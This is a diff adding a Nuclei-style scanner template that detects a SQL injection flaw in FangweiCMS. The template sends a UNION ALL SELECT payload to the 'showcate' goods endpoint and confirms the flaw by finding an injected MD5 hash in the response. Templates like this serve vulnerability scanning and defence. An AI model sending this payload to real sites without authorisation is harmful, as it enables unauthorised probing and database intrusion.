@@ -1,0 +1,20 @@
+id: fangweicms-sqli
+info:
+    name: fangweicms-sqli
+    author: xlens
+    severity: high
+    reference:
+        - http://www.wujunjie.net/index.php/2015/08/02/%E6%96%B9%E7%BB%B4%E5%9B%A2%E8%B4%AD4-3%E6%9C%80%E6%96%B0%E7%89%88sql%E6%B3%A8%E5%85%A5%E6%BC%8F%E6%B4%9E/
+    tags: xlens-seed,fangweicms-sqli
+variables:
+    rand: '{{rand_int(200000000,210000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/index.php?m=Goods&a=showcate&id=103%20UNION%20ALL%20SELECT%20CONCAT%28md5({{rand}})%29%23'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(md5(to_string(rand))))
